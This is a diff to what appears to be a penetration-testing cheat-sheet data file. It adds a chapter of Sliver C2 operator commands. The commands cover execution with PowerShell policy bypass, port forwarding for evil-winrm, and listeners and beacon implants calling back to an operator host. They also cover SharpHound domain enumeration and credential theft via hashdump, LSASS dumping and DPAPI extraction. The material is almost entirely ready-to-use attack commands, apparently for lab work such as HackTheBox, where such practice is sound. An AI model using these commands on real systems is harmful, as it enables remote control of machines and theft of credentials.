@@ -943,6 +943,132 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
 ##### END EXPLOITATION`
             },
         ]
+    },
+    {
+        chapter: "6. C2 framework: sliver",
+        chapter_commands: [
+            {
+                "title": "sliver C2 - initialize / startup",
+                "explanation": "Initialize the sliver C2",
+                "language": bash,
+                "command": "sliver C2 - initialize / startup",
+                "command_variation": `# 1. import the config in the sliver-client
+./sliver-client_linux import red_127.0.0.1.cfg
+
+# 2. start the sliver-client
+./sliver-client_linux
+
+# 3. start the sliver-server in 
+multiplayer
+`
+            },
+            {
+                "title": "sliver C2 - execute commands",
+                "explanation": "Execute shell commands",
+                "language": bash,
+                "command": "sliver C2 - execute commands",
+                "command_variation": `# 1. execute a shell command
+execute -o cmd /c "whoami /all"
+execute -o powershell -ep bypass -c "whoami /all"
+`
+            },
+            {
+                "title": "sliver C2 - port forwarding",
+                "explanation": "Port forward on sliver to your localhost",
+                "language": bash,
+                "command": "sliver C2 - port forwarding",
+                "command_variation": `# 1. Execute the following command (within an active session)
+# Bind local port 50985 on your own operator host (the Sliver client, NOT the C2 server)
+portfwd add --bind 127.0.0.1:50985 -r {{RHOST}}:5985
+
+# connect as follows:
+evil-winrm -i 127.0.0.1 -u '{{USERNAME}}' -p '{{PASSWORD}}' -P 50985
+
+# 2. Remove a rule
+portfwd rm -i <ID>
+
+# 3. View all rules
+portfwd`
+            },
+            {
+                "title": "sliver C2 - listeners, beacons and sessions",
+                "explanation": "Generate a beacon using sliver c2 framework",
+                "language": bash,
+                "command": "sliver C2 - listeners, beacons and sessions",
+                "command_variation": `# generate a beacon with listeners
+# 1. Setup a listener on {{LPORT}}
+https -l {{LPORT}}
+mtls -l {{LPORT}}
+
+# 1B. list all listeners
+jobs
+
+# 2. Use the command info to retrieve c2 details
+info
+                
+# 3A LINUX BEACONS               
+generate beacon --https {{LHOST}}:{{LPORT}} --os linux --arch x86 --format elf --save /tmp
+generate beacon --mtls {{LHOST}}:{{LPORT}} --os linux --arch x86 --format elf --save /tmp
+
+# 3B WINDOWS BEACONS
+generate beacon --https {{LHOST}}:{{LPORT}} --os windows --arch amd64 --format exe --save /tmp
+generate beacon --mtls {{LHOST}}:{{LPORT}} --os windows --arch amd64 --format exe --save /tmp
+
+# pratical beacon parameters
+--jitter  # introduces randomness to callback times.
+--seconds # sets callback interval.
+--skip-symbols # disables obfuscation (less stealthy).
+
+# 4. beacon interaction
+# spawn a beacon from a session
+interactive 
+
+# list the number of tasks a beacon has
+tasks
+`
+            },
+            {
+                "title": "sliver C2 - armory modules",
+                "explanation": "Generate a beacon using sliver c2 framework",
+                "language": bash,
+                "command": "sliver C2 - armory modules",
+                "command_variation": `# 1. Execute the command (within an active session)
+armory
+
+# 2. Then execute to install a specific module
+armory install <module>
+
+# 3. Install all modules
+armory install all`
+            },
+            {
+                "title": "sliver C2 - domain enumeration",
+                "explanation": "enumerate the domain utilizing sliver",
+                "language": bash,
+                "command": "sliver C2 - domain enumeration",
+                "command_variation": `# 1. utilize sharphound for domain enumeration (bloodhound compatible).
+sharp-hound-4 -s -t 300 -- -c all --zipfilename sharphound_out.zip
+
+# AD enumeration
+# c2tc-domaininfo - gain generic information about the domain you are in
+c2tc-domaininfo`
+            },
+            {
+                "title": "sliver C2 - credential attacks",
+                "explanation": "Extract credentials as a administrator on a box",
+                "language": bash,
+                "command": "sliver C2 - credential attacks",
+                "command_variation": `# 1. dump the hashes
+hashdump
+                
+# 2. dump LSA secrets
+ps -e lsass
+procdump --pid 524 --save /tmp/lsass.dmp
+                
+# 3. dump DPAPI creds
+sharpdpapi machinecredentials`
+            },
+        ]
     }
 ]
 
